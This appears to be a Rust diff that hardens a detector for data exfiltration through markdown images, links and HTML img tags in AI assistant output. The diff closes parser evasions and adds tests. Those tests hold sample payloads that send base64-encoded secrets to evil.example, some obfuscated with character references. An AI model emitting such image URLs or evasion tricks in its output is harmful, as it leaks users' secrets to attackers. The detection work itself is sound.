@@ -15,10 +15,9 @@ use super::{ModFinding, ModuleInstance, OpenCx, ScanCx};
 /// The module name.
 pub const NAME: &str = "exfil_markdown";
 
-const MAX_ALT: usize = 256;
-const MAX_LABEL: usize = 128;
+/// Longest link label (CommonMark allows 999 characters).
+const MAX_LABEL: usize = 999;
 const MAX_URL: usize = 4096;
-const MAX_TAG: usize = 4096;
 const MAX_TITLE: usize = 1024;
 const MAX_PARAMS: usize = 8;
 const MAX_QUERY: usize = 256;
@@ -27,10 +26,11 @@ struct Instance {
     allow: Vec<String>,
 }
 
-/// Open the module.
-pub fn open(cx: &OpenCx<'_>) -> Result<Box<dyn ModuleInstance>, String> {
+/// The `allow_hosts` param, each entry IDNA-normalised (lowercase punycode, no trailing dot) the way the `url`
+/// crate spells the host it is compared with.
+fn parse_allow(params: &serde_json::Value) -> Result<Vec<String>, String> {
     let mut allow = Vec::new();
-    match cx.params {
+    match params {
         serde_json::Value::Null => {}
         serde_json::Value::Object(m) => {
             for (k, v) in m {
@@ -44,12 +44,23 @@ pub fn open(cx: &OpenCx<'_>) -> Result<Box<dyn ModuleInstance>, String> {
                     let Some(s) = it.as_str() else {
                         return Err("`allow_hosts` entries must be strings".to_owned());
                     };
-                    let h = s.trim().trim_start_matches("*.").to_ascii_lowercase();
+                    let h = s.trim().trim_start_matches("*.").trim_end_matches('.');
+                    let bad = || format!("`allow_hosts` entry `{s}` is not a bare host name");
                     if h.is_empty()
-                        || h.bytes()
-                            .any(|b| b.is_ascii_whitespace() || b == b'/' || b == b':' || b == b'@')
+                        || h.bytes().any(|b| {
+                            b.is_ascii_whitespace()
+                                || matches!(b, b'/' | b':' | b'@' | b'?' | b'#' | b'\\')
+                        })
                     {
-                        return Err(format!("`allow_hosts` entry `{s}` is not a bare host name"));
+                        return Err(bad());
+                    }
+                    let u = Url::parse(&format!("http://{h}/")).map_err(|_| bad())?;
+                    let h = u
+                        .host_str()
+                        .map(|x| x.trim_end_matches('.').to_ascii_lowercase())
+                        .unwrap_or_default();
+                    if h.is_empty() {
+                        return Err(bad());
                     }
                     allow.push(h);
                 }
@@ -57,15 +68,23 @@ pub fn open(cx: &OpenCx<'_>) -> Result<Box<dyn ModuleInstance>, String> {
         }
         _ => return Err("params must be an object".to_owned()),
     }
+    Ok(allow)
+}
+
+/// Open the module.
+pub fn open(cx: &OpenCx<'_>) -> Result<Box<dyn ModuleInstance>, String> {
+    let allow = parse_allow(cx.params)?;
     Ok(Box::new(Instance { allow }))
 }
 
 impl ModuleInstance for Instance {
     fn scan(&self, text: &[u8], _cx: &ScanCx<'_>, out: &mut Vec<ModFinding>) {
-        if std::str::from_utf8(text).is_err() {
-            return;
-        }
+        // Invalid UTF-8 (a stray byte, a window cut mid-character) is not a reason to skip the text: the
+        // parsing below works on bytes, and each URL is taken up to its first invalid byte.
         let defs = definitions(text);
+        let closes = bracket_pairs(text);
+        // Img tags are not restarted inside an earlier tag, so each byte is scanned by at most one tag.
+        let mut tag_until = 0usize;
         let mut i = 0;
         while i < text.len() {
             let Some(off) = memchr::memchr2(b'[', b'<', &text[i..]) else {
@@ -73,19 +92,37 @@ impl ModuleInstance for Instance {
             };
             i += off;
             if text[i] == b'[' {
-                self.bracket(text, i, &defs, out);
+                self.bracket(text, i, &closes, &defs, out);
             } else {
-                self.angle(text, i, out);
+                self.angle(text, i, &mut tag_until, out);
             }
             i += 1;
         }
     }
 }
 
+/// The valid UTF-8 prefix of `b`.
+fn utf8_prefix(b: &[u8]) -> &str {
+    match std::str::from_utf8(b) {
+        Ok(s) => s,
+        Err(e) => std::str::from_utf8(&b[..e.valid_up_to()]).unwrap_or_default(),
+    }
+}
+
 impl Instance {
-    fn emit(&self, out: &mut Vec<ModFinding>, variant: &str, start: usize, end: usize, url: &str) {
-        let url = url.replace("&amp;", "&");
-        if suspicious(&url, &self.allow) {
+    /// Report the image or link when its URL carries data. `truncated`: the URL was longer than this module
+    /// reads, which is itself data-carrying, so only the scheme and host are checked.
+    fn emit(
+        &self,
+        out: &mut Vec<ModFinding>,
+        variant: &str,
+        start: usize,
+        end: usize,
+        url: &str,
+        truncated: bool,
+    ) {
+        let url = decode_refs(url);
+        if suspicious(&url, &self.allow, truncated) {
             out.push(ModFinding {
                 variant: variant.to_owned(),
                 start,
@@ -101,25 +138,24 @@ impl Instance {
         &self,
         t: &[u8],
         i: usize,
+        closes: &HashMap<usize, usize>,
         defs: &HashMap<String, String>,
         out: &mut Vec<ModFinding>,
     ) {
         let image = i > 0 && t[i - 1] == b'!';
-        let Some(j) = match_bracket(t, i, MAX_ALT) else {
+        let Some(&j) = closes.get(&i) else {
             return;
         };
         let start = if image { i - 1 } else { i };
         match t.get(j + 1) {
             Some(b'(') => {
-                if let Some((us, ue, end)) = parse_inline(t, j + 1) {
-                    if let Ok(u) = std::str::from_utf8(&t[us..ue]) {
-                        let v = if image { "image" } else { "link" };
-                        self.emit(out, v, start, end, u);
-                    }
+                if let Some((us, ue, end, cut)) = parse_inline(t, j + 1) {
+                    let v = if image { "image" } else { "link" };
+                    self.emit(out, v, start, end, utf8_prefix(&t[us..ue]), cut);
                 }
             }
             Some(b'[') if image => {
-                let Some(k) = match_bracket(t, j + 1, MAX_LABEL) else {
+                let Some(&k) = closes.get(&(j + 1)) else {
                     return;
                 };
                 let label = if k == j + 2 {
@@ -128,30 +164,36 @@ impl Instance {
                     &t[j + 2..k]
                 };
                 if let Some(u) = defs.get(&norm_label(label)) {
-                    self.emit(out, "image", start, k + 1, u);
+                    self.emit(out, "image", start, k + 1, u, false);
                 }
             }
             _ if image => {
                 if let Some(u) = defs.get(&norm_label(&t[i + 1..j])) {
-                    self.emit(out, "image", start, j + 1, u);
+                    self.emit(out, "image", start, j + 1, u, false);
                 }
             }
             _ => {}
         }
     }
 
-    /// `<` at `i`: an HTML img tag or an autolink.
-    fn angle(&self, t: &[u8], i: usize, out: &mut Vec<ModFinding>) {
+    /// `<` at `i`: an HTML img tag or an autolink. `tag_until`: the end of the last img tag scanned (an img
+    /// tag inside it is part of its attributes, as in a browser).
+    fn angle(&self, t: &[u8], i: usize, tag_until: &mut usize, out: &mut Vec<ModFinding>) {
         let rest = &t[i + 1..];
         if rest.len() > 3
             && rest[..3].eq_ignore_ascii_case(b"img")
             && (rest[3].is_ascii_whitespace() || rest[3] == b'/')
         {
-            let Some(end) = tag_end(t, i) else {
+            if i < *tag_until {
+                return;
+            }
+            let end = tag_end(t, i);
+            *tag_until = end.unwrap_or(t.len());
+            let Some(end) = end else {
                 return;
             };
             if let Some(src) = img_src(&t[i + 4..end - 1]) {
-                self.emit(out, "html_img", i, end, &src);
+                self.emit(out, "html_img", i, end, &src, false);
             }
             return;
         }
@@ -159,12 +201,17 @@ impl Instance {
             && (rest[..7].eq_ignore_ascii_case(b"http://")
                 || rest[..8].eq_ignore_ascii_case(b"https://"));
         if lower_http {
-            let limit = rest.len().min(MAX_URL);
-            for (k, &c) in rest[..limit].iter().enumerate() {
+            // No length cap: the scan stops at the next `<`, so autolink scans never overlap.
+            for (k, &c) in rest.iter().enumerate() {
                 if c == b'>' {
-                    if let Ok(u) = std::str::from_utf8(&rest[..k]) {
-                        self.emit(out, "link", i, i + 1 + k + 1, u);
-                    }
+                    self.emit(
+                        out,
+                        "link",
+                        i,
+                        i + 1 + k + 1,
+                        utf8_prefix(&rest[..k]),
+                        false,
+                    );
                     return;
                 }
                 if c.is_ascii_whitespace() || c == b'<' {
@@ -197,12 +244,36 @@ fn match_bracket(t: &[u8], open: usize, max: usize) -> Option<usize> {
     None
 }
 
+/// The matching `]` of every `[` in the text, in one linear pass (backslash escapes honoured). Image and link
+/// text has no length limit, so the match is not capped.
+fn bracket_pairs(t: &[u8]) -> HashMap<usize, usize> {
+    let mut m = HashMap::new();
+    let mut stack: Vec<usize> = Vec::new();
+    let mut k = 0;
+    while k < t.len() {
+        match t[k] {
+            b'\\' => k += 1,
+            b'[' => stack.push(k),
+            b']' => {
+                if let Some(o) = stack.pop() {
+                    m.insert(o, k);
+                }
+            }
+            _ => {}
+        }
+        k += 1;
+    }
+    m
+}
+
 fn is_ws(b: u8) -> bool {
     matches!(b, b' ' | b'\t' | b'\n' | b'\r')
 }
 
-/// Parse `(dest "title")` starting at the `(`. Returns (dest start, dest end, end after `)`).
-fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize)> {
+/// Parse `(dest "title")` starting at the `(`. Returns (dest start, dest end, end after `)`, truncated). A
+/// destination longer than `MAX_URL` is cut there and returned as truncated, with the image ending at the cut;
+/// a title longer than `MAX_TITLE` ends the image at the cut. Neither makes the image disappear.
+fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize, bool)> {
     let mut p = open + 1;
     while p < t.len() && is_ws(t[p]) {
         p += 1;
@@ -213,6 +284,9 @@ fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize)> {
         let mut k = us;
         while k < t.len() && k - us < MAX_URL && t[k] != b'>' && t[k] != b'\n' && t[k] != b'<' {
             k += 1;
+        }
+        if k - us >= MAX_URL && k < t.len() {
+            return Some((us, k, k, true));
         }
         if t.get(k) != Some(&b'>') {
             return None;
@@ -244,6 +318,9 @@ fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize)> {
         if p > t.len() || p == us {
             return None;
         }
+        if p - us >= MAX_URL && p < t.len() {
+            return Some((us, p, p, true));
+        }
         ue = p;
     }
     while p < t.len() && is_ws(t[p]) {
@@ -253,35 +330,47 @@ fn parse_inline(t: &[u8], open: usize) -> Option<(usize, usize, usize)> {
         if q == b'"' || q == b'\'' || q == b'(' {
             let close = if q == b'(' { b')' } else { q };
             let limit = t.len().min(p + 1 + MAX_TITLE);
-            let k = memchr::memchr(close, &t[p + 1..limit])?;
-            p = p + 1 + k + 1;
-            while p < t.len() && is_ws(t[p]) {
-                p += 1;
+            match memchr::memchr(close, &t[p + 1..limit]) {
+                Some(k) => {
+                    p = p + 1 + k + 1;
+                    while p < t.len() && is_ws(t[p]) {
+                        p += 1;
+                    }
+                }
+                None if limit < t.len() => return Some((us, ue, limit, false)),
+                None => return None,
             }
         }
     }
     if t.get(p) == Some(&b')') {
-        Some((us, ue, p + 1))
+        Some((us, ue, p + 1, false))
     } else {
         None
     }
 }
 
-/// The end (exclusive) of the HTML tag starting at `<` at `i`, honouring quoted attribute values.
+/// The end (exclusive) of the HTML tag starting at `<` at `i`, honouring quoted attribute values. As in the
+/// HTML tokenizer, a quote opens a value only right after `=` (and optional whitespace); elsewhere it is an
+/// ordinary character. `None` when the text ends inside the tag.
 fn tag_end(t: &[u8], i: usize) -> Option<usize> {
-    let limit = t.len().min(i + MAX_TAG);
     let mut quote = 0u8;
+    let mut after_eq = false;
     let mut k = i + 1;
-    while k < limit {
+    while k < t.len() {
         let c = t[k];
         if quote != 0 {
             if c == quote {
                 quote = 0;
             }
-        } else if c == b'"' || c == b'\'' {
+        } else if after_eq && (c == b'"' || c == b'\'') {
             quote = c;
+            after_eq = false;
         } else if c == b'>' {
             return Some(k + 1);
+        } else if c == b'=' {
+            after_eq = true;
+        } else if !is_ws(c) {
+            after_eq = false;
         }
         k += 1;
     }
@@ -439,8 +528,71 @@ fn value_suspicious(v: &str) -> bool {
     v.len() >= 64 || datalike(v, 24) || (v.len() >= 32 && v.contains(' '))
 }
 
-/// Whether the URL is an absolute http(s) URL that carries data, and its host is not allowed.
-fn suspicious(raw: &str, allow: &[String]) -> bool {
+/// Decode HTML character references (`&#58;`, `&#x3a;`, `&amp;`, `&colon;`…), which browsers and CommonMark
+/// renderers decode in a URL before fetching it.
+fn decode_refs(s: &str) -> String {
+    if !s.contains('&') {
+        return s.to_owned();
+    }
+    let mut out = String::with_capacity(s.len());
+    let mut rest = s;
+    while let Some(p) = rest.find('&') {
+        out.push_str(&rest[..p]);
+        rest = &rest[p..];
+        match char_ref(rest) {
+            Some((c, n)) => {
+                out.push(c);
+                rest = &rest[n..];
+            }
+            None => {
+                out.push('&');
+                rest = &rest[1..];
+            }
+        }
+    }
+    out.push_str(rest);
+    out
+}
+
+/// The character a `;`-terminated reference at the start of `s` (which starts with `&`) stands for, and the
+/// reference's length. Named references cover those that can spell or hide URL syntax.
+fn char_ref(s: &str) -> Option<(char, usize)> {
+    let semi = s.bytes().take(34).position(|b| b == b';')?;
+    let body = &s[1..semi];
+    let c = if let Some(num) = body.strip_prefix('#') {
+        let v = match num.strip_prefix(['x', 'X']) {
+            Some(h) => u32::from_str_radix(h, 16).ok()?,
+            None => num.parse::<u32>().ok()?,
+        };
+        char::from_u32(v)?
+    } else {
+        match body {
+            "amp" => '&',
+            "lt" => '<',
+            "gt" => '>',
+            "quot" => '"',
+            "apos" => '\'',
+            "colon" => ':',
+            "sol" => '/',
+            "bsol" => '\\',
+            "quest" => '?',
+            "equals" => '=',
+            "period" => '.',
+            "num" => '#',
+            "percnt" => '%',
+            "plus" => '+',
+            "commat" => '@',
+            "lpar" => '(',
+            "rpar" => ')',
+            _ => return None,
+        }
+    };
+    Some((c, semi + 1))
+}
+
+/// Whether the URL is an absolute http(s) URL that carries data, and its host is not allowed. A `truncated`
+/// URL (longer than this module reads) carries data by its length alone.
+fn suspicious(raw: &str, allow: &[String], truncated: bool) -> bool {
     let raw = raw.trim();
     let owned;
     let s = if raw.starts_with("//") {
@@ -466,6 +618,9 @@ fn suspicious(raw: &str, allow: &[String]) -> bool {
                 && host.as_bytes()[host.len() - a.len() - 1] == b'.')
     }) {
         return false;
+    }
+    if truncated {
+        return true;
     }
     if let Some(url::Host::Domain(d)) = u.host() {
         if d.split('.').any(|l| l.len() >= 40 || datalike(l, 32)) {
@@ -499,4 +654,116 @@ fn suspicious(raw: &str, allow: &[String]) -> bool {
         }
     }
     false
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::types::{Direction, SpanKind};
+
+    const DATA: &str = "https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY";
+
+    fn run(allow: &[&str], text: &[u8]) -> Vec<(String, usize, usize)> {
+        let inst = Instance {
+            allow: allow.iter().map(|s| (*s).to_owned()).collect(),
+        };
+        let cx = ScanCx {
+            kind: SpanKind::Assistant,
+            direction: Direction::Output,
+            path: "/",
+            history: false,
+            decoded: text,
+        };
+        let mut out = Vec::new();
+        inst.scan(text, &cx, &mut out);
+        out.into_iter()
+            .map(|f| (f.variant, f.start, f.end))
+            .collect()
+    }
+
+    #[test]
+    fn r1_invalid_utf8_elsewhere_does_not_hide_an_image() {
+        let img = format!("![x]({DATA})");
+        let mut t = b"bad \xff byte ".to_vec();
+        let at = t.len();
+        t.extend_from_slice(img.as_bytes());
+        t.extend_from_slice(b" cut \xe2\x82");
+        assert_eq!(run(&[], &t), vec![("image".to_owned(), at, at + img.len())]);
+    }
+
+    #[test]
+    fn r1_long_alt_text_does_not_hide_an_image() {
+        let img = format!("![{}]({DATA})", "a".repeat(400));
+        let f = run(&[], img.as_bytes());
+        assert_eq!(f, vec![("image".to_owned(), 0, img.len())]);
+    }
+
+    #[test]
+    fn r1_overlong_destination_is_reported_not_skipped() {
+        let img = format!("![x](https://evil.example/{})", "a".repeat(MAX_URL + 100));
+        let f = run(&[], img.as_bytes());
+        assert_eq!(f.len(), 1);
+        assert_eq!((f[0].0.as_str(), f[0].1), ("image", 0));
+        // An allowed host stays allowed even when cut.
+        assert!(run(&["evil.example"], img.as_bytes()).is_empty());
+    }
+
+    #[test]
+    fn r1_overlong_title_does_not_hide_an_image() {
+        let img = format!("![x]({DATA} \"{}\")", "t".repeat(MAX_TITLE + 10));
+        let f = run(&[], img.as_bytes());
+        assert_eq!(f.len(), 1);
+        assert_eq!((f[0].0.as_str(), f[0].1), ("image", 0));
+    }
+
+    #[test]
+    fn r1_long_img_tag_and_autolink_are_read() {
+        let tag = format!("<img alt=\"{}\" src=\"{DATA}\">", "a".repeat(5000));
+        assert_eq!(
+            run(&[], tag.as_bytes()),
+            vec![("html_img".to_owned(), 0, tag.len())]
+        );
+        let link = format!("<{DATA}&z={}>", "b".repeat(5000));
+        assert_eq!(
+            run(&[], link.as_bytes()),
+            vec![("link".to_owned(), 0, link.len())]
+        );
+    }
+
+    #[test]
+    fn r1_apostrophe_in_unquoted_value_does_not_hide_an_img_tag() {
+        let tag = format!("<img src=\"{DATA}\" alt=it's>");
+        let t = format!("{tag} and more text");
+        assert_eq!(
+            run(&[], t.as_bytes()),
+            vec![("html_img".to_owned(), 0, tag.len())]
+        );
+    }
+
+    #[test]
+    fn r1_character_references_are_decoded() {
+        let tag =
+            "<img src=\"https&#58;//evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY\">";
+        assert_eq!(
+            run(&[], tag.as_bytes()),
+            vec![("html_img".to_owned(), 0, tag.len())]
+        );
+        let img = "![x](&#104;ttps&colon;//evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)";
+        assert_eq!(
+            run(&[], img.as_bytes()),
+            vec![("image".to_owned(), 0, img.len())]
+        );
+        assert_eq!(decode_refs("a&amp;b&#x3A;&bogus;&"), "a&b:&bogus;&");
+    }
+
+    #[test]
+    fn r1_allow_hosts_are_idna_normalised() {
+        let p = serde_json::json!({"allow_hosts": ["Bücher.de.", "*.cdn.example"]});
+        let allow = parse_allow(&p).unwrap();
+        assert_eq!(allow, vec!["xn--bcher-kva.de", "cdn.example"]);
+        let img = "![x](https://bücher.de/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)";
+        let refs: Vec<&str> = allow.iter().map(String::as_str).collect();
+        assert!(run(&refs, img.as_bytes()).is_empty());
+        assert!(parse_allow(&serde_json::json!({"allow_hosts": ["a?b"]})).is_err());
+    }
 }
